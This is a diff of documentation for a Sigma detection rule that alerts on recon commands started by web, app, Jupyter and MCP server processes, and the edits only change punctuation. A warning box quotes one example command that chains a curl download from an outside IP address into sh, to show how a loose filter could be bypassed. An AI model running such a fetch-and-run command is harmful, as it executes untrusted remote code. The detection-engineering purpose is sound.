@@ -16,7 +16,7 @@ A web shell, a notebook exploit and a prompt-injected agent all end the same way
 
 ## The naive rule
 
-This rule alerts on recon tools wherever they run. The test events are seven process starts from Linux servers. Four are attacks through a web server, an app server, a Jupyter kernel and an MCP server; three are routine.
+This rule alerts on recon tools wherever they run. The test events are seven process starts from Linux servers. Four are attacks through a web server, an app server, a Jupyter kernel and an MCP server. Three are routine.
 
 ```sigma live targets="splunk,esql,kusto@microsoft_xdr" focus="6-11"
 title: Recon commands
@@ -128,14 +128,14 @@ filter:
   condition: not selection
 ```
 
-All seven behave as expected. PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again; that is the size of the gap you are accepting.
+All seven behave as expected. PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again. That is the size of the gap you are accepting.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
 > `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
 
 ## Where it breaks
 
-- **One hop only.** Most schemas carry the parent and nothing above it. An interactive shell, like the marimo terminal, alerts only if the shell's own command line gives it away; the commands typed into it have `bash` as their parent. Defender's `DeviceProcessEvents` adds `InitiatingProcessParentFileName`, and Elastic Defend records `process.Ext.ancestry`, so on those platforms add a native grandparent rule.
+- **One hop only.** Most schemas carry the parent and nothing above it. An interactive shell, like the marimo terminal, alerts only if the shell's own command line gives it away. The commands typed into it have `bash` as their parent. Defender's `DeviceProcessEvents` adds `InitiatingProcessParentFileName`, and Elastic Defend records `process.Ext.ancestry`, so on those platforms add a native grandparent rule.
 - **Runtimes are generic.** A bare `/python3` or `/node` parent is every script on the box. Name the runtime by its command line, as `selection_parent_runtime` does, and add your own app servers to it.
 - **Coding agents on laptops.** Claude Code, Cursor and similar coding agents exist to run shells. Scope this rule to servers, where an agent or MCP server has no business running `whoami`, and leave laptops to content rules.
 - **Masquerading parents.** A process named `nginx` in `/tmp` passes the parent check. Pair this rule with the location checks on [process masquerading](/docs/deeper/masquerading).
